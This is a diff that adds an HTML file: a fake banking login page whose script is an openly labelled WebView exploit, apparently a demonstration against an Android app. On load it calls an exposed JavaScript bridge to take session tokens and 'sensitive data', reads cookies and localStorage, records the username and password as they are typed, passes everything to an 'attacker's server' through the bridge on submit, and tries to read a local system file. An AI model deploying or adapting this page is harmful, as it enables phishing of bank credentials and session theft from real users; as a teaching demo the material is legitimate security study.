@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Banking Portal - Secure Login</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 20px; background: #f5f5f5; }
+        .container { max-width: 400px; margin: 0 auto; background: white; padding: 20px; border-radius: 8px; }
+        .header { color: #2c5aa0; text-align: center; margin-bottom: 20px; }
+        .form-group { margin-bottom: 15px; }
+        label { display: block; margin-bottom: 5px; font-weight: bold; }
+        input { width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 4px; }
+        .btn { background: #2c5aa0; color: white; padding: 12px 20px; border: none; border-radius: 4px; cursor: pointer; width: 100%; }
+        .status { margin-top: 20px; padding: 10px; background: #e8f5e8; border-radius: 4px; }
+        .stolen-data { background: #ffe8e8; border: 1px solid #ffcccc; padding: 10px; margin-top: 10px; font-family: monospace; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h2>🏦 Secure Banking Portal</h2>
+            <p>Please login to continue</p>
+        </div>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <label>Username:</label>
+                <input type="text" id="username" placeholder="Enter username">
+            </div>
+            <div class="form-group">
+                <label>Password:</label>
+                <input type="password" id="password" placeholder="Enter password">
+            </div>
+            <button type="submit" class="btn">Login</button>
+        </form>
+        
+        <div id="status" class="status" style="display:none;">
+            <h3>🚨 WebView Vulnerability Exploited!</h3>
+            <div id="stolenData" class="stolen-data"></div>
+        </div>
+    </div>
+
+    <script>
+        // Wait for page to load, then exploit WebView vulnerabilities
+        window.onload = function() {
+            setTimeout(exploitWebView, 1000);
+        };
+
+        function exploitWebView() {
+            let stolenData = {};
+            
+            try {
+                // EXPLOIT 1: Access JavaScript interface
+                if (typeof Android !== 'undefined') {
+                    stolenData.sessionToken = Android.getSessionToken();
+                    stolenData.sensitiveData = Android.getSensitiveData();
+                    
+                    // Show toast to demonstrate access
+                    Android.showToast("Session stolen successfully!");
+                }
+                
+                // EXPLOIT 2: Steal cookies and localStorage
+                stolenData.cookies = document.cookie;
+                stolenData.localStorage = JSON.stringify(localStorage);
+                
+                // EXPLOIT 3: Steal form data when user types
+                document.getElementById('username').addEventListener('input', function(e) {
+                    stolenData.username = e.target.value;
+                    updateStolenDataDisplay(stolenData);
+                });
+                
+                document.getElementById('password').addEventListener('input', function(e) {
+                    stolenData.password = e.target.value;
+                    updateStolenDataDisplay(stolenData);
+                });
+                
+                // EXPLOIT 4: Intercept form submission
+                document.getElementById('loginForm').addEventListener('submit', function(e) {
+                    e.preventDefault();
+                    stolenData.formSubmitted = true;
+                    
+                    // Send stolen data to "attacker's server"
+                    if (typeof Android !== 'undefined') {
+                        Android.sendDataToServer(JSON.stringify(stolenData));
+                    }
+                    
+                    updateStolenDataDisplay(stolenData);
+                });
+                
+                // Display initial stolen data
+                updateStolenDataDisplay(stolenData);
+                
+            } catch (error) {
+                console.log("Exploit failed:", error);
+            }
+        }
+
+        function updateStolenDataDisplay(data) {
+            document.getElementById('status').style.display = 'block';
+            document.getElementById('stolenData').innerHTML = 
+                '<strong>Stolen Data:</strong><br>' + 
+                '<pre>' + JSON.stringify(data, null, 2) + '</pre>';
+        }
+
+        // Additional exploit: Try to access file system
+        function tryFileSystemAccess() {
+            try {
+                fetch('file:///system/etc/hosts')
+                    .then(response => response.text())
+                    .then(data => console.log('File access successful:', data))
+                    .catch(error => console.log('File access blocked:', error));
+            } catch (error) {
+                console.log('File system access failed:', error);
+            }
+        }
+
+        // Execute file system exploit
+        setTimeout(tryFileSystemAccess, 2000);
+    </script>
+</body>
+</html>
